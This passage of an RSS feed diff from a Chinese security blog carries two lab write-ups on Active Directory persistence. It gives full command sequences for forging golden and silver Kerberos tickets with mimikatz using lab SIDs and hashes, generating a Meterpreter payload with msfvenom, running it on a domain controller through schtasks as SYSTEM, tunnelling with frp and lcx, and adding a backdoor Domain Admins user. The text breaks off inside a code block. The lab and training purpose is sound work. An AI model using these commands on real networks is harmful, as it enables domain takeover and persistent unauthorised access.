@@ -1,0 +1,3347 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>权限维持 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</link>
+    <description>Recent content in 权限维持 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Fri, 25 Sep 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>域控服务器权限维持：黄金票据</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%9F%9F%E6%8E%A7%E6%9C%8D%E5%8A%A1%E5%99%A8%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81-%E9%BB%84%E9%87%91%E7%A5%A8%E6%8D%AE/</link>
+      <pubDate>Fri, 25 Sep 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%9F%9F%E6%8E%A7%E6%9C%8D%E5%8A%A1%E5%99%A8%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81-%E9%BB%84%E9%87%91%E7%A5%A8%E6%8D%AE/</guid>
+      <description>通过使用mimikatz的Kerberos模块伪造黄金票据，获取到域控服务器的c盘访问权限，并利用metasploit拿下域控的shell，了解并掌握黄金票据的原理，符合实验预期。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用mimikatz的Kerberos模块伪造黄金票据，获取到域控服务器的c盘访问权限，并利用metasploit拿下域控的shell，了解并掌握黄金票据的原理，符合实验预期。</p>
+<h2 id="知识点">【知识点】</h2><p>黄金票据</p>
+<h2 id="实验原理">【实验原理】</h2><p>在网络安全领域，黄金票据是指能够绕过认证授权（Authentication and Authorization）机制并获得所需权限的票据。这种票据可以被攻击者收集和利用，从而从系统内部获取高权限，甚至完全控制系统。黄金票据通常是如下两种情况之一：</p>
+<ol>
+<li>Kerberos黄金票据：Kerberos黄金票据是指攻击者通过攻击目标主机的 Kerberos 服务，获取了有效 TGT (Ticket-Granting Ticket) 的凭证，从而能够有效绕过其他系统控制机制而直接访问目标系统的所有资源。攻击者通常会在目标主机上运行恶意软件或使用其他恶意攻击手段，通过收集系统中存在的凭证或使用暴力破解等方式获取有效 TGT 凭证。</li>
+<li>Windows漏洞利用中的票据提权：票据提权是指攻击者利用已获得的权限或漏洞，获取更高权限的方法。在 Windows 系统中，存在许多突破用户权限或绕过系统保护机制的漏洞，攻击者可以通过利用这些漏洞，提升自己的权限并获取黄金票据。攻击者通常可以通过获得 NTLM哈希值进行票据提权，或利用 Kerberos 明文密码的漏洞等手段进行攻击。</li>
+</ol>
+<p>黄金票据是一种危险的攻击形式，被攻击者利用后将对系统产生巨大威胁，因此需要采取一些措施来防止此类攻击。例如，需要定期更新密码和凭证、强化系统访问控制机制、禁用不必要的账户和服务等。同时，还需要采用一些高级安全解决方案，如使用网络监控软件来捕捉可疑事件、部署防火墙和入侵检测设备等对系统进行保护。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Windows 10 2台；Windows 2016 1台；</li>
+<li>交换机/路由：交换机 4台；路由器 1台；</li>
+<li>软件：mimikatz；metasploit；lcx；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><h2 id="实验预期">【实验预期】</h2><p>1.利用mimikatz内存注入黄金票据
+2.利用mimikatz伪造黄金票据文件
+3.利用任务计划执行木马拿shell</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1利用frp代理建立二级隧道">1.利用frp代理建立二级隧道</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
+<p>双击打开攻击机2-windows桌面【工具】的【frp】文件夹，在该文件夹空白处，右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>在命令提示符窗口中，输入以下命令，开启本地服务端代理监听7000端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c frps.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按下回车，远程连接目标服务器的SSH202.1.10.57服务器，ssh用户名为【test】，密码为【Com.1234】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按多次回车，执行frpc客户端与服务端连接。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c /tmp/frpc.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按多次回车，在网站门户2中开启frp服务端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frps -c /tmp/frps.ini &amp;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>双击打开桌面上的远程桌面，下拉【计算机】，选择【202.1.10.34】，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
+<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入命令并按回车，在网站门户1中开启frp客户端程序。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">frpc -c frpc.ini
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>依次双击打开桌面上的【工具】→【SocksCap64-4.7】文件夹，并双击打开【SocksCap64.exe】socks代理客户端软件。</p>
+<blockquote>
+<p>注：打开SocksCap64.exe会有些慢。</p>
+</blockquote>
+<p>在socks代理客户端软件窗口中，双击【远程桌面连接*32】图标。</p>
+<p>弹出远程桌面连接窗口，在计算机下拉框选择【10.0.18.22:1111】，完成后按回车。</p>
+<blockquote>
+<p>注：在第八单元的8.2子任务中将LCX添加注册表启动项，由本地3389端口转发本地1111端口，绕过防火墙限制。</p>
+</blockquote>
+<p>等待目标远程连接。</p>
+<p>等待目标远程连接后，弹出内网10.0.18.22窗口界面。</p>
+<h3 id="2利用mimikatz内存注入黄金票据">2.利用mimikatz内存注入黄金票据</h3><h4 id="1访问域控服务器的c盘">（1）访问域控服务器的C盘</h4><p>进入内网10.0.18.22远程窗口界面后，打开桌面上的【此电脑】，在地址栏输入【%userprofile%\AppData】并按回车进入<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录，在该文件夹内右键选择【在此处打开命令提示符】。</p>
+<p>弹出命令提示符窗口，输入以下命令并按回车，访问域控服务器的C盘提示是【拒绝访问】。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir \\windows2016\c$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h4 id="2利用mimikatz构造黄金票据">（2）利用mimikatz构造黄金票据</h4><p>输入以下命令并按回车，查看域的SID值，域的SID值为<code>S-1-5-21-878559410-3699841954-1022336717</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">wmic useraccount list brief
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：构造黄金票据条件需域的SID值、 Kerberos的hash及域名。
+SID：S-1-5-域-500，Administrator：系统管理员的用户帐户。默认情况下，它是唯一能够完全控制系统的用户帐户。
+SID：S-1-5-域-501，Guest：无个人帐户的人员的用户帐户。此用户帐户不需要密码。默认情况下，Guest 帐户被禁用。
+SID：S-1-5-域-502，KRBTGT：密钥分发中心 (KDC) 服务使用的服务帐户。</p>
+</blockquote>
+<p>回到攻击机2-windows界面，双击打开桌面的<code>secretsdump.txt</code>，可看到Kerberos的hash值为<code>304392e3c522896aa203cc5b78aed5f3</code>。</p>
+<blockquote>
+<p>注：构造黄金票据条件需域的SID值、 Kerberos的hash及域名。
+secretsdump.txt由第十单元的子任务10.2获得域所有用户的hash值。</p>
+</blockquote>
+<h4 id="3利用mimikatz内存注入黄金票据">（3）利用mimikatz内存注入黄金票据</h4><p>回到内网10.0.18.22远程窗口界面，在命令提示符窗口下，输入命令并按回车，清空当前所有票据。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">klist purge
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入命令并按回车，利用mimikatz的kerberos模块伪造黄金票据。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;kerberos::golden /admin:administrator  /domain:zhida.com /sid:S-1-5-21-878559410-3699841954-1022336717 /krbtgt:304392e3c522896aa203cc5b78aed5f3 /ptt&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：以下为mimikatz的kerberos模块参数详解：
+/admin=随意指定用户名。
+/sid=指定域的sid值。
+/krbtgt=指定kerberos的hash值。
+/ptt=表示的是Psss TheTicket攻击，是把生成的票据导入内存。</p>
+</blockquote>
+<p>输入以下命令并按回车，访问域控服务器的C盘，成功访问域控服务器的C盘目录，伪造黄金票据成功。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir \\windows2016\c$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="3利用mimikatz伪造生成黄金票据文件">3.利用mimikatz伪造生成黄金票据文件</h3><p>在命令提示符窗口下，输入命令并按回车，清空当前所有票据。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">klist purge
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，检测票据是否删除，结果为访问域控服务器的C盘提示是【拒绝访问】。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir \\windows2016\c$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入命令并按回车，利用mimikatz的kerberos模块伪造黄金票据并在当前目录下生成名为<code>ticket.kiribi</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;kerberos::golden /admin:administrator  /domain:zhida.com /sid:S-1-5-21-878559410-3699841954-1022336717 /krbtgt:304392e3c522896aa203cc5b78aed5f3&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：以下为mimikatz的kerberos模块参数详解：
+/admin=随意指定用户名。
+/sid=指定域的sid值。
+/krbtgt=指定kerberos的hash值。</p>
+</blockquote>
+<p>输入以下命令并按回车，利用mimikatz清除票据，再导入<code>ticket.kirbi</code>这个文件进行注入。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;kerberos::purge&#34; &#34;kerberos::ptt ticket.kirbi&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，访问域控服务器的C盘，成功访问域控服务器的C盘目录，伪造黄金票据成功。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir \\windows2016\c$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="4利用任务计划执行木马拿shell">4.利用任务计划执行木马拿shell</h3><h4 id="1生成windows木马文件">（1）生成windows木马文件</h4><p>回到攻击机2-Windows界面，在桌面右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>输入以下命令并按回车，在桌面生成Windows正向连接shell.exe文件木马。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">msfvenom -p windows/x64/meterpreter/bind_tcp LPORT=9998 -f exe -o shell.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>回到socks代理客户端界面，双击【Windows 命令处理程序 *32】图标，打开命令提示符窗口，使用socks代理DOS命令程序。</p>
+<h4 id="2开启metasploit并设置监听模块">（2）开启Metasploit并设置监听模块</h4><p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面。</p>
+<p>使用use参数选择指定模块，输入以下命令选择指定监听模块并按下回车，进入该模块如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/multi/handler
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令，更改payload为windows/x64/meterpreter/bind_tcp。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">windows</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">bind_tcp</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令设置目标监听IP。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set rhost 10.0.18.22
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用set命令设置目标监听端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set lport 9998
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>使用options命令，查看是否已设置正确。</p>
+<h4 id="3利用计划任务远程执行木马">（3）利用计划任务远程执行木马</h4><p>将生成的shell.exe文件复制到<code>C:\Users\xiaowang.ZHIDA\AppData</code>目录下。</p>
+<p>在命令提示符窗口下，输入以下命令并按回车，使用copy命令上传至域控服务器的C盘域管理员的AppData目录下。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">copy shell.exe \\windows2016\c$\Users\Administrator\AppData
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，创建在域中计划任务执行域控服务器上的<code>C:\Users\Administrator\AppData\shell.exe</code>并命名为test。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">schtasks /create /s windows2016.zhida.com /tn test /sc onstart /tr C:\Users\Administrator\AppData\shell.exe /ru system /f
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，执行在域控服务器中test的计划任务。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">schtasks /run /s windows2016.zhida.com /i /tn &#34;test&#34;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h4 id="4利用lcx工具端口转发">（4）利用lcx工具端口转发</h4><p>输入以下命令并按回车，使用lcx端口转发工具，转发由域控服务器的9998端口至内网主机【10.0.18.22】本地端口9998端口，下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lcx -tran 9998 10.0.30.169 9998
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h4 id="5获取会话">（5）获取会话</h4><p>回到Measploit窗口，输入run命令后，返回了一个session会话。</p>
+<blockquote>
+<p>注：多按几次回车，直至进入meterpreter模块。</p>
+</blockquote>
+<p>在meterpreter模块中输入shell命令，进入cmd控制台，并输入whoami按回车，返回当前用户为system。</p>
+<p>输入ipconfig命令，查看当前IP地址为10.0.30.169为域控服务器内网IP地址。</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用mimikatz的Kerberos模块伪造黄金票据，获取到域控服务器的c盘访问权限，并利用metasploit拿下域控的shell，了解并掌握黄金票据的原理，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>域控服务器权限维持：白银票据</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%9F%9F%E6%8E%A7%E6%9C%8D%E5%8A%A1%E5%99%A8%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81-%E7%99%BD%E9%93%B6%E7%A5%A8%E6%8D%AE/</link>
+      <pubDate>Mon, 21 Sep 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%9F%9F%E6%8E%A7%E6%9C%8D%E5%8A%A1%E5%99%A8%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81-%E7%99%BD%E9%93%B6%E7%A5%A8%E6%8D%AE/</guid>
+      <description>通过使用mimikatz伪造白银票据，可成功访问域控服务器c盘的权限，并添加域管理员用户，了解并掌握伪造白银票据的原理。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用mimikatz伪造白银票据，可成功访问域控服务器c盘的权限，并添加域管理员用户，了解并掌握伪造白银票据的原理。</p>
+<h2 id="知识点">【知识点】</h2><p>白银票据</p>
+<h2 id="实验原理">【实验原理】</h2><p>白银票据
+在网络安全领域，白银票据指的是攻击者通过获取受害者系统中的普通凭证，然后利用这些凭证将自己伪装成普通用户并以用户权限运行，从而获取受害者系统中一部分敏感资源或特权操作的方式。与黄金票据不同，白银票据无法直接绕过系统保护机制或获取超级管理员权限，但利用这种票据，攻击者仍然可能对目标系统造成损害。</p>
+<p>攻击者通常会使用一些工具（如 Mimikatz、WCE等）从受害者计算机中提取出用户的普通凭证，例如NTLM哈希或者明文密码。然后，攻击者就可以利用这些凭证来伪造成普通用户进行攻击，获取目标系统中的一些资源或者执行某些特权操作。</p>
+<p>白银票据不同于黄金票据，它无法直接绕过访问控制机制或取得特权操作。但攻击者仍然可以利用白银票据在目标系统上稳定地运行，获取系统中部分资源和权限。因此，在网络安全保护中，不仅要注意防止黄金票据的攻击，还需要对受害者系统的普通凭证进行保护。例如使用NTLMv2, 设定合理的密码复杂度长度和复杂度，禁用本地共享和单点登录等来提高系统的安全性。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Windows 10 2台；Windows 2016 1台；</li>
+<li>交换机/路由：交换机 4台；路由器 1台；</li>
+<li>软件：mimikatz；PsExec；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><h2 id="实验预期">【实验预期】</h2><h2 id="实验步骤">【实验步骤】</h2><h3 id="1前期准备工作">1.前期准备工作</h3><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左下方的【攻击机2-Windows】，按右键，在弹出的菜单中选择【控制台】，登录【攻击机2-Windows】界面。</p>
+<p>双击打开桌面上的远程桌面，单击【连接】按钮，连接目标202.1.10.34服务器。</p>
+<p>进入远程桌面窗口，关闭服务器管理器窗口，在桌面shift+右键弹出菜单，选择【在此处打开命令提示符】。</p>
+<p>弹出命令提示符窗口后，输入以下命令并按回车，使用net use命令使门户网站1【202.1.10.34】与内网域主机【10.0.18.22】之间建立ipc$连接。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net use \\10.0.18.22\ipc$ &#34;Xw@A0107.&#34; /user:&#34;xiaowang@zhida.com&#34;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：创建ipc格式为：【net use \IP\ipc “密码” /user:“账户名” 】。
+在第八单元的8.1子任务EarthWorm一级隧道代理得知10.0.18.22内网主机用户名为【xiaowang】，密码为【Xw@A0107.】。</p>
+</blockquote>
+<p>输入【net use】命令并按回车，查看ipc是否建立成功，结果显示已成功建立ipc。</p>
+<p>输入以下命令并按回车，利用PsExec.exe远程连接10.0.18.22的ipc$，并成功进入【10.0.18.22】的cmd窗口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">PsExec.exe -accepteula \\10.0.18.22 -s cmd.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：以下为参数解释：
+-accepteula参数=指定是否自动接受Microsoft软件许可条款。
+-s=指定在远程主机上以system账户来运行程序。</p>
+</blockquote>
+<p>输入以下并按回车，使用cd命令进入xiaowang账户的AppData目录。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\xiaowang.ZHIDA\AppData
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，访问域控服务器的C盘失败。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir \\windows2016.zhida.com\c$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用mimikatz的kerberos模块伪造白银票据。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mimikatz.exe &#34;kerberos::golden /user:administrator /domain:zhida.com /sid:S-1-5-21-878559410-3699841954-1022336717 /target:windows2016.zhida.com /rc4:997d64c82b3663e82f47bfdb1b675a02 /service:cifs /ptt&#34; exit
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注:以下为mimikatz的kerberos模块参数详解：
+/user=随意填写用户名
+/domain=指定域名
+/sid=由第十单元子任务10.3得知域的sid值为S-1-5-21-878559410-3699841954-1022336717
+/target=指定目标主机
+/service=指定需要伪造的服务
+/ptt=进行内存票据注入
+/rc4=此处hash为域控机器账号的hash值，由第十单元的子任务10.2得知hash值为997d64c82b3663e82f47bfdb1b675a02。</p>
+</blockquote>
+<p>输入以下命令并按回车，成功可访问域控服务器的C盘。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dir \\windows2016.zhida.com\c$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，添加【demo】用户，密码为【123qwe!@#】到域中。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user demo 123qwe!@# /add /domain
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用net命令查看用户是否添加成功，可看到已添加成到域中demo用户。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user /domain
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用net命令将demo用户添加到域管理员组。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net group &#34;Domain Admins&#34; demo /add /domain
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，使用net命令查询域管理员组，结果显示查询域管理员用户组为【Administrator】和【demo】用户。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net group &#34;domain admins&#34; /domain
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>注：若访问域控服务器的C盘失败或添加域用户失败，再次使用以下命令并按回车，重新在内存中注入票据。</p>
+</blockquote>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
